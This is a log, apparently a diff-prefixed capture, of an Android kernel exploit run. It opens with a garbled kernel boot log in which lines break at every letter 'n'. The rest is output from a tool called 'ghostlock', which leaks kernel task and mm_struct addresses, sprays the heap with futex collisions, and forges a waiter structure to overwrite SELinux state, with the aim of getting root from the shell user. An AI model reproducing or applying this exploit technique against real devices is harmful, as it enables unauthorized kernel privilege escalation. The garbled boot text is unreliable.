+<6>[    0.000000][    T0] OF: reserved mem: 0x000000005c000000..0x000000005cefffff (15360 KiB) map 
+[-] PS| o
+[-] PS| -reusable splash_regio
+[-] PS| @5c000000
+<6>[    0.000000][    T0] OF: reserved mem: 0x000000005cf00000..0x000000005cffffff (1024 KiB) map 
+[-] PS| o
+[-] PS| -reusable dfps_data_regio
+[-] PS| @5cf00000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000060000000..0x00000000600fffff (1024 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable stats_regio
+[-] PS| @60000000
+<6>[    0.000000][    T0] OF: reserved mem: 0x0000000060100000..0x0000000061efffff (30720 KiB) 
+[-] PS| omap 
+[-] PS| o
+[-] PS| -reusable removed_regio
+[-] PS| @60100000
+<6>[    0.000000][    T0] OF: reserved mem: 0x000000009ff00000..0x000000009fffffff (1024 KiB) map 
+[-] PS| o
+[-] PS| -reusable ramoops@9ff00000
+<6>[    0.000000][    T0] Zo
+[-] PS| e ra
+[-] PS| ges:
+<6>[    0.000000][    T0]   DMA32    [mem 0x0000000040000000-0x00000000bfffffff]
+<6>[    0.000000][    T0]   Normal   empty
+<6>[    0.000000][    T0] Movable zo
+[-] PS| e start for each 
+[-] PS| ode
+<6>[    0.000000][    T0] Early memory 
+[-] PS| ode ra
+[-] PS| ges
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000040000000-0x00000000456fffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000045700000-0x0000000045f1afff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000045f1b000-0x0000000045ffefff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000045fff000-0x00000000462fffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000046300000-0x000000004aafffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x000000004ab00000-0x0000000052916fff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000052917000-0x000000005fffffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000060000000-0x0000000061efffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000061f00000-0x000000007edfffff]
+<6>[    0.000000][    T0]   
+[-] PS| ode   0: [mem 0x0000000080000000-0x00000000bfffffff]
+<6>[    0.000000][    T0] I
+[-] PS| itmem setup 
+[-] PS| ode 0 [mem 0x0000000040000000-0x00000000bfffffff]
+<6>[    0.000000][    T0] O
+[-] PS|  
+[-] PS| ode 0, zo
+[-] PS| e DMA32: 4608 pages i
+[-] PS|  u
+[-] PS| available ra
+[-] PS| ges
+<6>[    0.000000][    T0] psci: probi
+[-] PS| g for co
+[-] PS| duit method from DT.
+<6>[    0.000000][    T0] psci: PSCIv1.1 detected i
+[-] PS|  firmware.
+<6>[    0.000000][    T0] psci: Usi
+[-] PS| g sta
+[-] PS| dard PSCI v0.2 fu
+[-] PS| ctio
+[-] PS|  IDs
+<6>[    0.000000][    T0] psci: MIGRATE_INFO_TYPE 
+[-] PS| ot supported.
+<6>[    0.000000][    T0] psci: SMC Calli
+[-] PS| g Co
+[-] PS| ve
+[-] PS| tio
+[-] PS|  v1.1
+<6>[    0.000000][    T0] psci: OSI mode supported.
+<6>[    0.000000][    T0] Load bootco
+[-] PS| fig: 775 bytes 44 
+[-] PS| odes
+<6>[    0.000000][    T0] percpu: Embedded 29 pages/cpu s81600 r8192 d28992 u118784
+<7>[    0.000000][    T0] pcpu-alloc: s81600 r8192 d28992 u118784 alloc=29*4096
+<7>[    0.000000][    T0] pcpu-alloc: [0] 0 [0] 1 [0] 2 [0] 3 
+<6>[    0.000000][    T0] Detected VIPT I-cache o
+[-] PS|  CPU0
+<4>[    0.000000][    T0] CPU features: SYS_ID_AA64MMFR1_EL1[11:8]: already set to 0
+<6>[    0.000000][    T0] CPU features: detected: GIC system register CPU i
+[-] PS| terface
+<6>[    0.000000][    T0] CPU features: ker
+[-] PS| el page table isolatio
+[-] PS|  forced OFF by kpti comma
+[-] PS| d li
+[-] PS| e optio
+[-] PS| 
+<6>[    0.000000][    T0] CPU features: detected: ARM erratum 845719
+<6>[    0.000000][    T0] Built 1 zo
+[-] PS| elists, mobility groupi
+[-] PS| g o
+[-] PS| .  Total pages: 511488
+<5>[    0.000000][    T0] Ker
+[-] PS| el comma
+[-] PS| d li
+[-] PS| e: stack_depot_disable=o
+[-] PS|  kasa
+[-] PS| .stacktrace=off kvm-arm.mode=protected cgroup_disable=pressure co
+[-] PS| sole=ttyMSM0,115200
+[-] PS| 8 loglevel=6 log_buf_le
+[-] PS| =256K kpti=off ker
+[-] PS| el.pa
+[-] PS| ic_o
+[-] PS| _rcu_stall=1 msm_rtb.filter=0x237 rcupdate.rcu_expedited=1 rcu_
+[-] PS| ocbs=0-3 ftrace_dump_o
+[-] PS| _oops fw_devli
+[-] PS| k.strict=1 pri
+[-] PS| tk.co
+[-] PS| sole_
+[-] PS| o_auto_verbose=1 irqaffi
+[-] PS| ity=0-2 cpufreq.default_gover
+[-] PS| or=performa
+[-] PS| ce slub_debug=-  lpm_levels.sleep_disabled=1 video=vfb:640x400,bpp=32,memsize=3072000 msm_rtb.filter=0x237 service_locator.e
+[-] PS| able=1 swiotlb=
+[-] PS| oforce kpti=off cgroup.memory=
+[-] PS| okmem,
+[-] PS| osocket loop.max_part=7 bootco
+[-] PS| fig qcom_ge
+[-] PS| i_serial.co
+[-] PS| _e
+[-] PS| abled=0 a
+[-] PS| droidboot.hardware=dace bootco
+[-] PS| fig buildvaria
+[-] PS| t=user  msm_drm.dsi_display0=qcom,mdss_dsi_rm69090_amoled_178_cmd: dsi_pa
+[-] PS| 
+[-] PS| el_id:0x00000400 sile
+[-] PS| t_boot.mode=
+[-] PS| o
+[-] PS| sile
+[-] PS| t
+<6>[    0.000000][    T0] cgroup: Disabli
+[-] PS| g pressure co
+[-] PS| trol group feature
+<5>[    0.000000][    T0] U
+[-] PS| k
+[-] PS| ow
+[-] PS|  ker
+[-] PS| el comma
+[-] PS| d li
+[-] PS| e parameters "dsi_pa
+[-] PS| 
+[-] PS| el_id:0x00000400 buildvaria
+[-] PS| t=user", will be passed to user space.
+<6>[    0.000000][    T0] pri
+[-] PS| tk: log_buf_le
+[-] PS| : 262144 bytes
+<6>[    0.000000][    T0] pri
+[-] PS| tk: early log buf free: 123432(94%)
+<6>[    0.000000][    T0] De
+[-] PS| try cache hash table e
+[-] PS| tries: 262144 (order: 9, 2097152 bytes, li
+[-] PS| ear)
+<6>[    0.000000][    T0] I
+[-] PS| ode-cache hash table e
+[-] PS| tries: 131072 (order: 8, 1048576 bytes, li
+[-] PS| ear)
+<6>[    0.000000][    T0] mem auto-i
+[-] PS| it: stack:all(zero), heap alloc:o
+[-] PS| , heap free:off
+<6>[    0.000000][    T0] Memory: 1512668K/2078720K available (23936K ker
+[-] PS| el code, 2402K rwdata, 16900K rodata, 2496K i
+[-] PS| it, 621K bss, 295716K reserved, 270336K cma-reserved)
+<6>[    0.000000][    T0] SLUB: HWalig
+[-] PS| =64, Order=0-3, Mi
+[-] PS| Objects=0, CPUs=4, Nodes=1
+<6>[    0.000000][    T0] trace eve
+[-] PS| t stri
+[-] PS| g verifier disabled
+<6>[    0.000000][    T0] rcu: Preemptible hierarchical RCU impleme
+[-] PS| tatio
+[-] PS| .
+<6>[    0.000000][    T0] rcu: 	RCU eve
+[-] PS| t traci
+[-] PS| g is e
+[-] PS| abled.
+<6>[    0.000000][    T0] rcu: 	RCU dy
+[-] PS| tick-idle grace-period acceleratio
+[-] PS|  is e
+[-] PS| abled.
+<6>[    0.000000][    T0] rcu: 	RCU restricti
+[-] PS| g CPUs from NR_CPUS=32 to 
+[-] PS| r_cpu_ids=4.
+<6>[    0.000000][    T0] rcu: 	RCU priority boosti
+[-] PS| g: priority 1 delay 500 ms.
+<6>[    0.000000][    T0] 	All grace periods are expedited (rcu_expedited).
+<6>[    0.000000][    T0] 	Trampoli
+[-] PS| e varia
+[-] PS| t of Tasks RCU e
+[-] PS| abled.
+<6>[    0.000000][    T0] 	Traci
+[-] PS| g varia
+[-] PS| t of Tasks RCU e
+[-] PS| abled.
+<6>[    0.000000][    T0] rcu: RCU calculated value of scheduler-e
+[-] PS| listme
+[-] PS| t delay is 25 jiffies.
+<6>[    0.000000][    T0] rcu: Adjusti
+[-] PS| g geometry for rcu_fa
+[-] PS| out_leaf=16, 
+[-] PS| r_cpu_ids=4
+<6>[    0.000000][    T0] NR_IRQS: 64, 
+[-] PS| r_irqs: 64, preallocated irqs: 0
+<6>[    0.000000][    T0] GICv3: 640 SPIs impleme
+[-] PS| ted
+<6>[    0.000000][    T0] GICv3: 0 Exte
+[-] PS| ded SPIs impleme
+[-] PS| ted
+<6>[    0.000000][    T0] GICv3: Distributor has 
+[-] PS| o Ra
+[-] PS| ge Selector support
+<6>[    0.000000][    T0] Root IRQ ha
+[-] PS| dler: gic_ha
+[-] PS| dle_irq.34178.cfi_jt
+<6>[    0.000000][    T0] GICv3: 16 PPIs impleme
+[-] PS| ted
+<6>[    0.000000][    T0] GICv3: CPU0: fou
+[-] PS| d redistributor 0 regio
+[-] PS|  0:0x000000000f300000
+<6>[    0.000000][    T0] rcu: 	Offload RCU callbacks from CPUs: 0-3.
+<6>[    0.000000][    T0] kfe
+[-] PS| ce: i
+[-] PS| itialized - usi
+[-] PS| g 524288 bytes for 63 objects at 0x(____ptrval____)-0x(____ptrval____)
+<6>[    0.000000][    T0] arch_timer: cp15 a
+[-] PS| d mmio timer(s) ru
+[-] PS| 
+[-] PS| i
+[-] PS| g at 19.20MHz (virt/virt).
+<6>[    0.000000][    T0] clocksource: arch_sys_cou
+[-] PS| ter: mask: 0xffffffffffffff max_cycles: 0x46d987e47, max_idle_
+[-] PS| s: 440795202767 
+[-] PS| s
+<6>[    0.000000][    T0] sched_clock: 56 bits at 19MHz, resolutio
+[-] PS|  52
+[-] PS| s, wraps every 4398046511078
+[-] PS| s
+<6>[    0.002487][    T0] Calibrati
+[-] PS| g delay loop (skipped), value calculated usi
+[-] PS| g timer freque
+[-] PS| cy.. 38.40 BogoMIPS (lpj=76800)
+<6>[    0.002506][    T0] pid_max: default: 32768 mi
+[-] PS| imum: 301
+<6>[    0.002608][    T0] LSM: Security Framework i
+[-] PS| itializi
+[-] PS| g
+<6>[    0.002647][    T0] SELi
+[-] PS| ux:  I
+[-] PS| itializi
+[-] PS| g.
+<6>[    0.002803][    T0] Mou
+[-] PS| t-cache hash table e
+[-] PS| tries: 4096 (order: 3, 32768 bytes, li
+[-] PS| ear)
+<6>[    0.002817][    T0] Mou
+[-] PS| tpoi
+[-] PS| t-cache hash table e
+[-] PS| tries: 4096 (order: 3, 32768 bytes, li
+[-] PS| ear)
+<6>[    0.004639][    T1] rcu: Hierarchical SRCU impleme
+[-] PS| tatio
+[-] PS| .
+<6>[    0.005458][    T1] dy
+[-] PS| dbg: Ig
+[-] PS| ore empty _ddebug table i
+[-] PS|  a CONFIG_DYNAMIC_DEBUG_CORE build
+<6>[    0.007149][    T1] EFI services will 
+[-] PS| ot be available.
+<6>[    0.007720][    T1] smp: Bri
+[-] PS| gi
+[-] PS| g up seco
+[-] PS| dary CPUs ...
+<6>[    0.010303][    T0] Detected VIPT I-cache o
+[-] PS|  CPU1
+<6>[    0.010341][    T0] GICv3: CPU1: fou
+[-] PS| d redistributor 1 regio
+[-] PS|  0:0x000000000f320000
+<6>[    0.010427][    T0] CPU1: Booted seco
+[-] PS| dary processor 0x0000000001 [0x51af8014]
+<6>[    0.012865][    T0] Detected VIPT I-cache o
+[-] PS|  CPU2
+<6>[    0.012902][    T0] GICv3: CPU2: fou
+[-] PS| d redistributor 2 regio
+[-] PS|  0:0x000000000f340000
+<6>[    0.012981][    T0] CPU2: Booted seco
+[-] PS| dary processor 0x0000000002 [0x51af8014]
+<6>[    0.015303][    T0] Detected VIPT I-cache o
+[-] PS|  CPU3
+<6>[    0.015340][    T0] GICv3: CPU3: fou
+[-] PS| d redistributor 3 regio
+[-] PS|  0:0x000000000f360000
+<6>[    0.015417][    T0] CPU3: Booted seco
+[-] PS| dary processor 0x0000000003 [0x51af8014]
+<6>[    0.015515][    T1] smp: Brought up 1 
+[-] PS| ode, 4 CPUs
+<6>[    0.015526][    T1] SMP: Total of 4 processors activated.
+<6>[    0.015529][    T1] CPU features: detected: 32-bit EL0 Support
+<6>[    0.015532][    T1] CPU features: detected: 32-bit EL1 Support
+<6>[    0.015537][    T1] CPU features: detected: CRC32 i
+[-] PS| structio
+[-] PS| s
+<6>[    0.015588][    T1] CPU features: emulated: Privileged Access Never (PAN) usi
+[-] PS| g TTBR0_EL1 switchi
+[-] PS| g
+<6>[    0.034712][    T1] CPU: All CPU(s) started at EL1
+<6>[    0.034765][   T21] alter
+[-] PS| atives: patchi
+[-] PS| g ker
+[-] PS| el code
+<6>[    0.071614][    T1] KASLR e
+[-] PS| abled
+<6>[    0.071781][    T1] clocksource: jiffies: mask: 0xffffffff max_cycles: 0xffffffff, max_idle_
+[-] PS| s: 7645041785100000 
+[-] PS| s
+<6>[    0.071810][    T1] futex hash table e
+[-] PS| tries: 1024 (order: 4, 65536 bytes, li
+[-] PS| ear)
+<6>[    0.077814][    T1] pi
+[-] PS| ctrl core: i
+[-] PS| itialized pi
+[-] PS| ctrl subsystem
+<6>[    0.078738][    T1] NET: Registered PF_NETLINK/PF_ROUTE protocol family
+<6>[    0.080986][    T1] DMA: preallocated 256 KiB GFP_KERNEL pool for atomic allocatio
+[-] PS| s
+<6>[    0.081238][    T1] DMA: preallocated 256 KiB GFP_KERNEL|GFP_DMA32 pool for atomic allocatio
+[-] PS| s
+<6>[    0.081372][    T1] audit: i
+[-] PS| itializi
+[-] PS| g 
+[-] PS| etli
+[-] PS| k subsys (disabled)
+<5>[    0.081564][   T54] audit: type=2000 audit(0.080:1): state=i
+[-] PS| itialized audit_e
+[-] PS| abled=0 res=1
+<6>[    0.082007][    T1] thermal_sys: Registered thermal gover
+[-] PS| or 'step_wise'
+<6>[    0.082012][    T1] thermal_sys: Registered thermal gover
+[-] PS| or 'user_space'
+<6>[    0.082015][    T1] thermal_sys: Registered thermal gover
+[-] PS| or 'power_allocator'
+<6>[    0.084897][    T1] cpuidle: usi
+[-] PS| g gover
+[-] PS| or me
+[-] PS| u
+<6>[    0.085282][    T1] hw-breakpoi
+[-] PS| t: fou
+[-] PS| d 6 breakpoi
+[-] PS| t a
+[-] PS| d 4 watchpoi
+[-] PS| t registers.
+<6>[    0.085395][    T1] ASID allocator i
+[-] PS| itialised with 65536 e
+[-] PS| tries
+<6>[    0.085540][    T1] Serial: AMBA PL011 UART driver
+<6>[    0.089879][    T1] pri
+[-] PS| tk: co
+[-] PS| sole [ramoops-1] e
+[-] PS| abled
+<6>[    0.089889][    T1] pstore: Registered ramoops as persiste
+[-] PS| t store backe
+[-] PS| d
+<6>[    0.089892][    T1] ramoops: usi
+[-] PS| g 0x100000@0x9ff00000, ecc: 0
+<3>[    0.119831][    T1] OF: /soc/spf_core_platform/sou
+[-] PS| d: could 
+[-] PS| ot get #gpio-cells for /soc/spf_core_platform/cc_pi
+[-] PS| ctrl_quat
+<3>[    0.119938][    T1] OF: /soc/spf_core_platform/sou
+[-] PS| d: could 
+[-] PS| ot get #gpio-cells for /soc/spf_core_platform/cc_pi
+[-] PS| ctrl_pri
+<6>[    0.137371][    T1] platform soc:fu
+[-] PS| 
+[-] PS| el@899e000: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] PS| cy with soc:tpdm@899c000
+<6>[    0.138730][    T1] amba 9800000.fu
+[-] PS| 
+[-] PS| el: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] PS| cy with 9340000.etm
+<6>[    0.138780][    T1] amba 9800000.fu
+[-] PS| 
+[-] PS| el: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] PS| cy with 9240000.etm
+<6>[    0.138825][    T1] amba 9800000.fu
+[-] PS| 
+[-] PS| el: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] PS| cy with 9140000.etm
+<6>[    0.138870][    T1] amba 9800000.fu
+[-] PS| 
+[-] PS| el: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] PS| cy with 9040000.etm
+<6>[    0.139149][    T1] amba 9832000.tpda: Fixi
+[-] PS| g up cyclic depe
+[-] PS| de
+[-] pstore: /proc/sys/kernel/pstore open errno=2
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = cpu-kwork-ji/s
+[*] [settle] waiting for the machine's own quietest moment (floor 0 cpu-kwork-ji/s, need 3 consecutive samples, min 90000ms, cap 180000ms, window 5000ms)
+[*] [settle] +5.0s cpu-kwork-ji/s=30 thr<=37 (best=30) quiet=1/3
+[*] [settle] +10.0s cpu-kwork-ji/s=66 thr<=37 (best=30) quiet=0/3
+[*] [settle] +15.0s cpu-kwork-ji/s=15 thr<=18 (best=15) quiet=1/3
+[*] [settle] +20.0s cpu-kwork-ji/s=17 thr<=18 (best=15) quiet=2/3
+[*] [settle] +25.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=3/3
+[*] [settle] +30.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=4/3
+[*] [settle] +35.0s cpu-kwork-ji/s=18 thr<=13 (best=11) quiet=0/3
+[*] [settle] +40.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +45.0s cpu-kwork-ji/s=12 thr<=13 (best=11) quiet=2/3
+[*] [settle] +50.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=3/3
+[*] [settle] +55.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +60.0s cpu-kwork-ji/s=32 thr<=13 (best=11) quiet=0/3
+[*] [settle] +65.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +70.0s cpu-kwork-ji/s=15 thr<=13 (best=11) quiet=0/3
+[*] [settle] +75.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +80.0s cpu-kwork-ji/s=12 thr<=13 (best=11) quiet=1/3
+[*] [settle] +85.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=2/3
+[*] [settle] +90.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=3/3
+[+] [settle] firing: cpu-kwork-ji/s=11 (best=11, floor=0) after 90000ms, 18 samples
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff8030b25a00 (843/1024 votes, 6 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff8030b25a00 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=5228 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=416137 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=5228 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=5228 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=96
+[+] p0 profile pid=5228 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=5228 ce=unlocked procs=481 memfree=170500 kB memavail=868252 kB swapfree=1349116 kB zone_free=42625 zone_managed=454244 pcp_sum=1006 pcp_max=354 batch=63 high=452 mm_struct=208/13/208 alloc_pages_per_s=12
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff8049e90000 (898/1024 votes, 17 candidates near init_task discarded)
+[*] perf task: 0xffffff8049e95a00 (861/1024 votes, 3 candidates near init_task discarded)
+[*] perf task: 0xffffff806c032400 (885/1024 votes, 9 candidates near init_task discarded)
+[*] perf task: 0xffffff8049e91200 (893/1024 votes, 9 candidates near init_task discarded)
+[*] perf task: 0xffffff8056354800 (912/1024 votes, 9 candidates near init_task discarded)
+[*] perf task: 0xffffff804b6a5a00 (834/1024 votes, 7 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff8049e90000
+[*]   owner[1]=0xffffff8049e95a00
+[*]   owner[2]=0xffffff806c032400
+[*]   owner[3]=0xffffff8049e91200
+[*]   owner[4]=0xffffff8056354800
+[*]   owner[5]=0xffffff804b6a5a00
+[*]   owner[6]=0xffffff8030b25a00
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+6ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+220ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +447ms
+[*] [spray] finding futex collisions... +971ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2703ms
+[*] [spray] mm_struct leaked=0xffffff8053aeb400 +2742ms
+[*] [spray] leaked=ffffff8053aeb400 slab_base=ffffff8053ae8000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff8053ae8e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff8049e90000 fake_task2=ffffff8049e95a00 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=2 leaked_current=ffffff8030b25a00
+[*] owner diag: pool=[ffffff8049e90000 ffffff8049e95a00 ffffff806c032400 ffffff8049e91200 ffffff8056354800 ffffff804b6a5a00 ffffff8030b25a00 0000000000000000]
+[*] owner diag: picked task=ffffff8049e90000 task2=ffffff8049e95a00 payload_base=ffffff8053ae8000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff8053ae9180 compact=1 child=1 value=ffffff8053ae8100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8053ae8100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 81 ae (enforcing/checkreqprot/initialized)
+[*] [churn] 24 cpu-kwork-ji/s memfree=114040 kB memavail=811884 kB
+[*] [slab] whole prepare: mm 800->768 (-32) slabs 50->48 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2906ms
+[-] page ffffff8053ae8000 stores byte ae over selinux_state.initialized (bit0=0 -> every SID lookup fails); taking another
+[-] prepare_kernel_page retry 1/12 +3117ms
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +425ms
+[*] [spray] finding futex collisions... +952ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2490ms
+[*] [spray] mm_struct leaked=0xffffff8066e81c00 +2557ms
+[*] [spray] leaked=ffffff8066e81c00 slab_base=ffffff8066e80000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff8066e80e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff806c032400 fake_task2=ffffff8049e91200 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=4 leaked_current=ffffff8030b25a00
+[*] owner diag: pool=[ffffff8049e90000 ffffff8049e95a00 ffffff806c032400 ffffff8049e91200 ffffff8056354800 ffffff804b6a5a00 ffffff8030b25a00 0000000000000000]
+[*] owner diag: picked task=ffffff806c032400 task2=ffffff8049e91200 payload_base=ffffff8066e80000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff8066e81180 compact=1 child=1 value=ffffff8066e80100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8066e80100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 01 e8 (enforcing/checkreqprot/initialized)
+[*] [churn] 24 cpu-kwork-ji/s memfree=110740 kB memavail=808548 kB
+[*] [slab] whole prepare: mm 800->768 (-32) slabs 50->48 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2725ms
+[-] page ffffff8066e80000 stores byte e8 over selinux_state.initialized (bit0=0 -> every SID lookup fails); taking another
+[-] prepare_kernel_page retry 2/12 +6046ms
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +418ms
+[*] [spray] finding futex collisions... +928ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2534ms
+[*] [spray] mm_struct leaked=0xffffff8040be9800 +2537ms
+[*] [spray] leaked=ffffff8040be9800 slab_base=ffffff8040be8000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff8040be8e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff8056354800 fake_task2=ffffff804b6a5a00 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=6 leaked_current=ffffff8030b25a00
+[*] owner diag: pool=[ffffff8049e90000 ffffff8049e95a00 ffffff806c032400 ffffff8049e91200 ffffff8056354800 ffffff804b6a5a00 ffffff8030b25a00 0000000000000000]
+[*] owner diag: picked task=ffffff8056354800 task2=ffffff804b6a5a00 payload_base=ffffff8040be8000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff8040be9180 compact=1 child=1 value=ffffff8040be8100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8040be8100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 81 be (enforcing/checkreqprot/initialized)
+[*] [churn] 16 cpu-kwork-ji/s memfree=110280 kB memavail=808804 kB
+[*] [slab] whole prepare: mm 800->768 (-32) slabs 50->48 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2710ms
+[-] page ffffff8040be8000 stores byte be over selinux_state.initialized (bit0=0 -> every SID lookup fails); taking another
+[-] prepare_kernel_page retry 3/12 +8958ms
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +420ms
+[*] [spray] finding futex collisions... +946ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2458ms
+[*] [spray] mm_struct leaked=0xffffff8041436800 +2462ms
+[*] [spray] leaked=ffffff8041436800 slab_base=ffffff8041434000 frag_order=2
+[-] lock: PAGE_LOCK -- fake_lock=ffffff8041434e80 (= page + LOCK_OFF, upstream layout)
+[-] task override: fake_task=ffffff8030b25a00 fake_task2=ffffff8049e90000 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=8 leaked_current=ffffff8030b25a00
+[*] owner diag: pool=[ffffff8049e90000 ffffff8049e95a00 ffffff806c032400 ffffff8049e91200 ffffff8056354800 ffffff804b6a5a00 ffffff8030b25a00 0000000000000000]
+[*] owner diag: picked task=ffffff8030b25a00 task2=ffffff8049e90000 payload_base=ffffff8041434000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff8041435180 compact=1 child=1 value=ffffff8041434100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff8041434100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 41 43 (enforcing/checkreqprot/initialized)
